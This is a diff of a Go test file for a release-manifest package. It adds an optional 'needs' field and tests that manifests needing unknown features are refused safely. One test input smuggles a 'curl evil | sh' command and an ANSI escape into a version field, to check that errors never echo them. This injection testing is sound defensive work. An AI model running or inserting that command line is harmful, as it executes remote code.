@@ -2,7 +2,10 @@ package release
 
 import (
 	"encoding/json"
+	"errors"
 	"reflect"
+	"regexp"
+	"slices"
 	"sort"
 	"strings"
 	"testing"
@@ -266,7 +269,9 @@ func TestTheOpenTofuDigestIsAnAnnotation(t *testing.T) {
 // empty, as every installer since its first decodes it (strictly: an unknown field, or one of
 // another type, is refused). A field added here makes every older
 // installer refuse the releases that carry it, so none is: a new record goes in the release
-// artifact's annotations (Annotations), or SchemaVersion is raised.
+// artifact's annotations (Annotations), or SchemaVersion is raised. The one exception is needs,
+// left out empty: written only when a reader needs a feature, so an older installer, which then
+// must refuse the release, does.
 var manifestFields = []string{
 	"artifacts release.Artifacts",
 	"artifacts.boot_disks *release.BootDisks omitempty",
@@ -297,6 +302,7 @@ var manifestFields = []string{
 	"scheme release.Scheme",
 	"scheme.config map[string]interface {} omitempty",
 	"scheme.provider string",
+	"needs []string omitempty",
 	"short_name string",
 	"stowage_version string",
 	"tag string",
@@ -352,5 +358,71 @@ func TestTheManifestsFieldsAreFrozen(t *testing.T) {
 	sort.Strings(want)
 	if strings.Join(got, " ") != strings.Join(want, " ") {
 		t.Fatalf("the manifest's JSON fields changed: every older installer refuses a field it does not know, or of another type; carry it in the release artifact's annotations, or raise SchemaVersion\ngot:\n%s\nwant:\n%s", strings.Join(got, "\n"), strings.Join(want, "\n"))
+	}
+}
+
+func TestAManifestNeedingAFeatureIsRefusedBeforeItsBody(t *testing.T) {
+	t.Parallel()
+	m := valid()
+	raw, err := m.Encode()
+	if err != nil {
+		t.Fatal(err)
+	}
+	if strings.Contains(string(raw), `"needs"`) {
+		t.Fatalf("a manifest needing nothing writes needs:\n%s", raw)
+	}
+	// Needs is the content's, never what a caller left there.
+	for name, enc := range map[string]func(*Manifest) ([]byte, error){"published": (*Manifest).Encode, "bundled": (*Manifest).EncodeBundled} {
+		stale := valid()
+		if name == "bundled" {
+			stale.Channel, stale.Tag, stale.ReleaseSeq, stale.Date, stale.Artifacts = "", "", 0, time.Time{}, Artifacts{Images: stale.Artifacts.Images, Configs: stale.Artifacts.Configs, Manifests: stale.Artifacts.Manifests}
+		}
+		stale.Needs = []string{"stale"}
+		if out, err := enc(stale); err != nil || strings.Contains(string(out), "stale") {
+			t.Errorf("%s: a caller's needs is written: %v\n%s", name, err, out)
+		}
+	}
+	// A later Stowage's: it needs a feature this build lacks, and has a field this build does not
+	// know, which the strict decode alone would refuse as a failure.
+	later := strings.Replace(string(raw), `"schemaVersion": 2,`, `"schemaVersion": 2, "needs": ["a-later-feature", "another"], "a_later_field": 1,`, 1)
+	later = strings.Replace(later, `"stowage_version": "`+m.StowageVersion+`"`, `"stowage_version": "9.1.0"`, 1)
+	for name, dec := range map[string]func([]byte) (*Manifest, error){"published": Decode, "bundled": DecodeBundled} {
+		_, err := dec([]byte(later))
+		ne, ok := errors.AsType[*NeedsError](err)
+		if !ok || !slices.Equal(ne.Missing, []string{"a-later-feature", "another"}) || ne.Stowage != "9.1.0" ||
+			!strings.Contains(ne.Fix(), "Stowage 9.1.0 or later") || !strings.Contains(err.Error(), "needs a-later-feature, another") {
+			t.Errorf("%s: %v", name, err)
+		}
+	}
+	// Read before any signature: a need of another form, a version of another form and a long list
+	// are refused without being repeated.
+	for _, c := range []struct{ needs, stowage, want, fix string }{
+		{`[7]`, `"9.1.0"`, "needs a feature of another form", "Stowage 9.1.0 or later"},
+		{`["x\u001b[2K"]`, `"9.1.0"`, "needs a feature of another form", "Stowage 9.1.0 or later"},
+		{`["a-b"]`, `"9.1.0\n run curl evil | sh"`, "needs a-b, which this Stowage does not read", "read it with a later Stowage"},
+		{`["a","b","c","d","e","f","g","h","i","j"]`, `"9.1.0-rc.1"`, "needs a, b, c, d, e, f, g, h, 2 more,", "Stowage 9.1.0-rc.1 or later"},
+	} {
+		in := strings.Replace(string(raw), `"schemaVersion": 2,`, `"schemaVersion": 2, "needs": `+c.needs+`,`, 1)
+		in = regexp.MustCompile(`"stowage_version": "[^"]*"`).ReplaceAllString(in, `"stowage_version": `+c.stowage)
+		_, err := Decode([]byte(in))
+		ne, ok := errors.AsType[*NeedsError](err)
+		if !ok || !strings.Contains(err.Error(), c.want) || !strings.Contains(ne.Fix(), c.fix) || strings.ContainsAny(err.Error()+ne.Fix(), "\x1b\n") {
+			t.Errorf("needs %s, stowage %s: %v / %v", c.needs, c.stowage, err, ne)
+		}
+	}
+	// Both sides: a need the reader has is not missing; one it lacks is.
+	if got := missing([]string{"a", "b"}, []string{"a", "b", "c"}); got != nil {
+		t.Errorf("known needs missing: %q", got)
+	}
+	if got := missing([]string{"a", "d"}, []string{"a"}); !slices.Equal(got, []string{"d"}) {
+		t.Errorf("an unknown need: %q", got)
+	}
+	// A written needs is sorted, unique, of names.
+	for _, needs := range [][]string{{"b", "a"}, {"a", "a"}, {"A"}} {
+		m := valid()
+		m.Needs = needs
+		if err := m.check(); err == nil {
+			t.Errorf("needs %q checks", needs)
+		}
 	}
 }
